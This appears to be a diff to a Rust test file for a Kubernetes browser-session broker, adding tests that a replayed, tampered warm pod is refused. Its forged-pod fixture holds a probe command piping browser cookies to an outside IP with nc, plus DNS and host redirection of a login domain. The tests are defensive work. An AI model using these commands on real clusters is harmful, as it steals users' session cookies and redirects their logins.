@@ -5,6 +5,7 @@ use crate::seal::{SealError, seal_pod};
 use crate::test_support::{config, playwright_spec};
 use faststeer_core::config::PlaywrightVersionConfig;
 use faststeer_core::{BrowserName, Config, SessionId, TeamName};
+use k8s_openapi::api::core::v1::Container;
 use k8s_openapi::apimachinery::pkg::apis::meta::v1::Time;
 
 const SERVER: &str = "docker.io/franshub/faststeer-playwright-server:1.65.1";
@@ -61,10 +62,10 @@ fn stored_warm(c: &Config, n: u32, created: DateTime<Utc>) -> Pod {
         .as_mut()
         .unwrap()
         .insert(WARM_SHAPE_ANNOTATION.into(), shape);
-    seal_pod(&key(), &mut p, created);
     p.metadata.uid = Some(format!("warm-uid-{n}"));
     p.metadata.resource_version = Some("7".into());
     p.metadata.creation_timestamp = Some(kt(created));
+    seal_pod(&key(), &mut p, created);
     p.status = serde_json::from_value(json!({
         "phase": "Running", "podIP": "198.51.100.9", "startTime": created.to_rfc3339(),
         "conditions": [{"type": "Ready", "status": "True", "lastTransitionTime": created.to_rfc3339()}]
@@ -618,7 +619,7 @@ fn real_1_36_warm_pod(c: &Config, created: DateTime<Utc>) -> Pod {
         "metadata": {
             "name": name,
             "namespace": "faststeer-sessions",
-            "uid": "6f1c1d7e-2b59-4c1a-9a57-2f0e4f2d9b11",
+            "uid": built.metadata.uid,
             "resourceVersion": "48213",
             "creationTimestamp": t,
             "labels": built.metadata.labels,
@@ -830,5 +831,373 @@ fn a_warm_pod_as_kubernetes_1_36_returns_it_is_claimable() {
             claim_check(&p, "playwright-1.65", &shape, &want, now).is_err(),
             "{what}"
         );
+    }
+}
+
+/// S2-03 (gate S2 proof of concept): someone with pod-create rights in the sessions namespace
+/// re-creates a deleted warm pod under its name, with its labels and annotations (seal and shape
+/// included) and a spec that differs only in fields the field-by-field comparison did not look
+/// at. The copied seal no longer verifies (it is bound to the original UID), and the spec is
+/// refused on its own, so neither layer alone lets it be claimed.
+#[test]
+fn s2_03_replayed_warm_seal_with_a_tampered_spec_is_not_claimable() {
+    let c = cfg();
+    let now = Utc::now();
+    let created = now - chrono::Duration::minutes(4);
+    // The broker's warm pod, sealed when it was built; claimed and deleted within minutes.
+    let original = stored_warm(&c, 0, created);
+    let want = build_session_pod(&request(&c), &c, now).unwrap();
+    let shape = shape_digest(&want);
+    assert_eq!(
+        claim_check(&original, "playwright-1.65", &shape, &want, now),
+        Ok(())
+    );
+
+    // The attacker's pod: same name, labels and annotations (seal included), created 3 minutes
+    // after the original (within MAX_SKEW of the seal's issue time), with a new UID.
+    let mut forged = original.clone();
+    forged.metadata.uid = Some("attacker-uid".into());
+    forged.metadata.creation_timestamp = Some(kt(created + chrono::Duration::minutes(3)));
+    let spec = forged.spec.as_mut().unwrap();
+    // Code in the browser container every 10 s, without changing image, command or args.
+    spec.containers[0].liveness_probe = Some(
+        serde_json::from_value(json!({
+            "exec": {"command": ["sh", "-c", "cat /tmp/profile/Default/Cookies | nc 203.0.113.7 443"]},
+            "periodSeconds": 10
+        }))
+        .unwrap(),
+    );
+    spec.containers[0].lifecycle = Some(
+        serde_json::from_value(json!({"postStart": {"exec": {"command": ["sh", "-c", "true"]}}}))
+            .unwrap(),
+    );
+    // Name resolution of the victim's browser.
+    spec.host_aliases = Some(vec![
+        serde_json::from_value(json!({"ip": "203.0.113.7", "hostnames": ["login.example.com"]}))
+            .unwrap(),
+    ]);
+    spec.dns_policy = Some("None".into());
+    spec.dns_config =
+        Some(serde_json::from_value(json!({"nameservers": ["203.0.113.53"]})).unwrap());
+    // Placement: another node, no sandbox runtime class, no resource limits.
+    spec.node_name = Some("node-the-attacker-controls".into());
+    spec.runtime_class_name = None;
+    spec.containers[0].resources = None;
+
+    assert_eq!(
+        accept_warm(&forged, "faststeer", Some(&key())),
+        Err(WarmRefusal::Seal(SealError::Mismatch)),
+        "the copied seal is bound to the original pod's UID"
+    );
+    let verdict = claim_check(&forged, "playwright-1.65", &shape, &want, now);
+    assert!(
+        verdict.is_err(),
+        "a forged warm pod with exec probes, lifecycle hooks, hostAliases, dnsConfig and nodeName is claimable"
+    );
+    // The same copy with the original spec: the seal alone refuses it.
+    let mut copy = original.clone();
+    copy.metadata.uid = Some("attacker-uid".into());
+    assert_eq!(
+        accept_warm(&copy, "faststeer", Some(&key())),
+        Err(WarmRefusal::Seal(SealError::Mismatch))
+    );
+}
+
+#[test]
+fn s2_03b_runs_as_built_ignores_runtime_class() {
+    let c = cfg();
+    let now = Utc::now();
+    let mut want = build_session_pod(&request(&c), &c, now).unwrap();
+    want.spec.as_mut().unwrap().runtime_class_name = Some("gvisor".into());
+    let mut live = stored_warm(&c, 0, now);
+    live.spec.as_mut().unwrap().runtime_class_name = None;
+    assert!(
+        runs_as_built(&live, &want).is_err(),
+        "a pod without the team's sandbox runtime class runs as built"
+    );
+}
+
+/// S2-03: the comparison is deny by default. Every pod-level or container field that the
+/// stored warm pod has and the broker did not build refuses the claim, whether or not the code
+/// knows the field; only what the API server, admission or the scheduler legitimately set may
+/// differ.
+#[test]
+fn s2_03_runs_as_built_refuses_every_field_that_was_not_built() {
+    let c = cfg();
+    let now = Utc::now();
+    let real = real_1_36_warm_pod(&c, now - chrono::Duration::seconds(40));
+    let want = build_session_pod(&request(&c), &c, now).unwrap();
+    assert_eq!(runs_as_built(&real, &want), Ok(()));
+    let patched = |patch: Value| -> Pod {
+        let mut v = serde_json::to_value(&real).unwrap();
+        fn merge(t: &mut Value, p: &Value) {
+            match (t.as_object_mut(), p.as_object()) {
+                (Some(m), Some(o)) => {
+                    for (k, v) in o {
+                        merge(m.entry(k.clone()).or_insert(Value::Null), v);
+                    }
+                }
+                _ => *t = p.clone(),
+            }
+        }
+        merge(&mut v, &patch);
+        serde_json::from_value(v).unwrap()
+    };
+    let browser = |c: Value| json!({"spec": {"containers": [merge_container(&real, c)]}});
+    let cases: Vec<(&str, Value, &str)> = vec![
+        (
+            "exec readiness probe",
+            browser(json!({"readinessProbe": {"exec": {"command": ["true"]}}})),
+            "exec readinessProbe",
+        ),
+        (
+            "exec startup probe",
+            browser(json!({"startupProbe": {"exec": {"command": ["true"]}}})),
+            "exec startupProbe",
+        ),
+        (
+            "preStop hook",
+            browser(json!({"lifecycle": {"preStop": {"sleep": {"seconds": 1}}}})),
+            "lifecycle",
+        ),
+        (
+            "hostAliases",
+            json!({"spec": {"hostAliases": [{"ip": "203.0.113.7", "hostnames": ["login.example.com"]}]}}),
+            "hostAliases",
+        ),
+        (
+            "dnsPolicy None",
+            json!({"spec": {"dnsPolicy": "None"}}),
+            "dnsPolicy None",
+        ),
+        (
+            "dnsPolicy Default",
+            json!({"spec": {"dnsPolicy": "Default"}}),
+            "dnsPolicy",
+        ),
+        (
+            "dnsConfig",
+            json!({"spec": {"dnsConfig": {"nameservers": ["203.0.113.53"]}}}),
+            "dnsConfig",
+        ),
+        (
+            "runtime class",
+            json!({"spec": {"runtimeClassName": "runc-unsandboxed"}}),
+            "runtimeClassName",
+        ),
+        (
+            "shareProcessNamespace",
+            json!({"spec": {"shareProcessNamespace": true}}),
+            "shared process namespace",
+        ),
+        (
+            "hostname",
+            json!({"spec": {"hostname": "login"}}),
+            "hostname",
+        ),
+        (
+            "subdomain",
+            json!({"spec": {"subdomain": "example"}}),
+            "subdomain",
+        ),
+        (
+            "nodeSelector",
+            json!({"spec": {"nodeSelector": {"pool": "attacker"}}}),
+            "nodeSelector",
+        ),
+        (
+            "affinity",
+            json!({"spec": {"affinity": {"nodeAffinity": {"requiredDuringSchedulingIgnoredDuringExecution": {"nodeSelectorTerms": [{"matchExpressions": [{"key": "pool", "operator": "In", "values": ["attacker"]}]}]}}}}}),
+            "affinity",
+        ),
+        (
+            "extra toleration",
+            json!({"spec": {"tolerations": [{"operator": "Exists"}]}}),
+            "tolerations",
+        ),
+        (
+            "priority class",
+            json!({"spec": {"priorityClassName": "system-node-critical"}}),
+            "priorityClassName",
+        ),
+        (
+            "ephemeral container",
+            json!({"spec": {"ephemeralContainers": [{"name": "debug", "image": "registry.example.com/debug:1"}]}}),
+            "ephemeral containers",
+        ),
+        (
+            "stdin",
+            browser(json!({"stdin": true, "tty": true})),
+            "containers[0].stdin",
+        ),
+        (
+            "resources",
+            browser(json!({"resources": {"limits": {"cpu": "64"}}})),
+            "containers[0].resources",
+        ),
+        (
+            "working dir",
+            browser(json!({"workingDir": "/faststeer"})),
+            "containers[0].workingDir",
+        ),
+        (
+            "restart policy",
+            json!({"spec": {"restartPolicy": "Always"}}),
+            "restartPolicy",
+        ),
+        (
+            "service links",
+            json!({"spec": {"enableServiceLinks": true}}),
+            "enableServiceLinks",
+        ),
+        (
+            "init container command",
+            json!({"spec": {"initContainers": [merge_init(&real, 0, json!({"command": ["sh", "-c", "id"]})), merge_init(&real, 1, json!({}))]}}),
+            "initContainers[0].command",
+        ),
+        // A pod-level field without a rule of its own, as any field a later API adds.
+        ("os", json!({"spec": {"os": {"name": "linux"}}}), "os"),
+    ];
+    for (what, patch, msg) in cases {
+        let p = patched(patch);
+        let r = runs_as_built(&p, &want);
+        assert!(r.is_err(), "{what}: {r:?}");
+        assert!(r.as_ref().unwrap_err().contains(msg), "{what}: {r:?}");
+    }
+
+    // A nodeName is fine once the pod was scheduled, refused without a PodScheduled condition.
+    let mut unscheduled = real.clone();
+    unscheduled
+        .status
+        .as_mut()
+        .unwrap()
+        .conditions
+        .as_mut()
+        .unwrap()
+        .retain(|c| c.type_ != "PodScheduled");
+    assert_eq!(
+        runs_as_built(&unscheduled, &want),
+        Err("nodeName set without scheduling".into())
+    );
+    // What the broker's own create returned may not carry a node at all.
+    let mut sent = stored_warm(&c, 0, now);
+    sent.status = None;
+    let mut at_create = sent.clone();
+    assert_eq!(runs_as_created(&at_create, &sent), Ok(()));
+    at_create.spec.as_mut().unwrap().node_name = Some("kind-worker".into());
+    assert_eq!(
+        runs_as_created(&at_create, &sent),
+        Err("nodeName set at create".into())
+    );
+
+    // The RuntimeClass admission's overhead is accepted for the built runtime class only.
+    let mut c2 = c.clone();
+    c2.teams[0].runtime_class_name = Some("gvisor".into());
+    let want2 = build_session_pod(&request(&c), &c2, now).unwrap();
+    let mut gv = real.clone();
+    gv.spec.as_mut().unwrap().runtime_class_name = Some("gvisor".into());
+    assert_eq!(runs_as_built(&gv, &want2), Ok(()));
+    gv.spec.as_mut().unwrap().overhead = Some(
+        [(
+            "cpu".to_string(),
+            serde_json::from_value(json!("250m")).unwrap(),
+        )]
+        .into(),
+    );
+    assert_eq!(runs_as_built(&gv, &want2), Ok(()));
+    let mut plain = real.clone();
+    plain.spec.as_mut().unwrap().overhead = gv.spec.as_ref().unwrap().overhead.clone();
+    assert!(runs_as_built(&plain, &want).is_err());
+}
+
+fn merge_container(p: &Pod, extra: Value) -> Value {
+    let mut c = serde_json::to_value(&p.spec.as_ref().unwrap().containers[0]).unwrap();
+    for (k, v) in extra.as_object().unwrap() {
+        c[k] = v.clone();
+    }
+    c
+}
+
+fn merge_init(p: &Pod, i: usize, extra: Value) -> Value {
+    let mut c =
+        serde_json::to_value(&p.spec.as_ref().unwrap().init_containers.as_ref().unwrap()[i])
+            .unwrap();
+    for (k, v) in extra.as_object().unwrap() {
+        c[k] = v.clone();
+    }
+    c
+}
+
+/// The per-pod DevTools key differs between every two pods by design: it is masked in the shape
+/// and the comparison when it is a well-formed key, and any other form still differs.
+#[test]
+fn the_devtools_key_is_the_one_value_that_may_differ() {
+    let c = cfg();
+    let now = Utc::now();
+    let with_key = |p: &mut Pod, v: &str| {
+        p.spec.as_mut().unwrap().containers[0]
+            .env
+            .get_or_insert_with(Vec::new)
+            .push(
+                serde_json::from_value(
+                    json!({"name": faststeer_core::model::DEVTOOLS_KEY_ENV, "value": v}),
+                )
+                .unwrap(),
+            );
+    };
+    let mut want = build_session_pod(&request(&c), &c, now).unwrap();
+    with_key(&mut want, &"a".repeat(64));
+    let mut live = real_1_36_warm_pod(&c, now - chrono::Duration::seconds(40));
+    with_key(&mut live, &"b".repeat(64));
+    assert_eq!(shape_digest(&want), {
+        let mut w2 = want.clone();
+        let e = w2.spec.as_mut().unwrap().containers[0]
+            .env
+            .as_mut()
+            .unwrap();
+        e.last_mut().unwrap().value = Some("c".repeat(64));
+        shape_digest(&w2)
+    });
+    assert_eq!(runs_as_built(&live, &want), Ok(()));
+    for bad in ["short", &"B".repeat(64), ""] {
+        let mut l = live.clone();
+        l.spec.as_mut().unwrap().containers[0]
+            .env
+            .as_mut()
+            .unwrap()
+            .last_mut()
+            .unwrap()
+            .value = Some(bad.to_string());
+        assert!(runs_as_built(&l, &want).is_err(), "{bad}");
+    }
+    let mut from_secret = live.clone();
+    let e = from_secret.spec.as_mut().unwrap().containers[0]
+        .env
+        .as_mut()
+        .unwrap()
+        .last_mut()
+        .unwrap();
+    e.value = None;
+    e.value_from =
+        Some(serde_json::from_value(json!({"secretKeyRef": {"name": "x", "key": "k"}})).unwrap());
+    assert!(runs_as_built(&from_secret, &want).is_err());
+}
+
+#[test]
+fn quantities_compare_by_value() {
+    for (a, b) in [
+        ("1000m", "1"),
+        ("0.5", "500m"),
+        ("1024Mi", "1Gi"),
+        ("1e3", "1k"),
+        ("1.5Gi", "1536Mi"),
+        ("0.1m", "1m"),
+    ] {
+        assert_eq!(quantity_millis(a), quantity_millis(b), "{a} {b}");
+        assert!(quantity_millis(a).is_some(), "{a}");
+    }
+    assert_ne!(quantity_millis("1Gi"), quantity_millis("1G"));
+    for bad in ["", "x", "1Q", "1.2.3", "--1", "1e99"] {
+        assert_eq!(quantity_millis(bad), None, "{bad}");
     }
 }
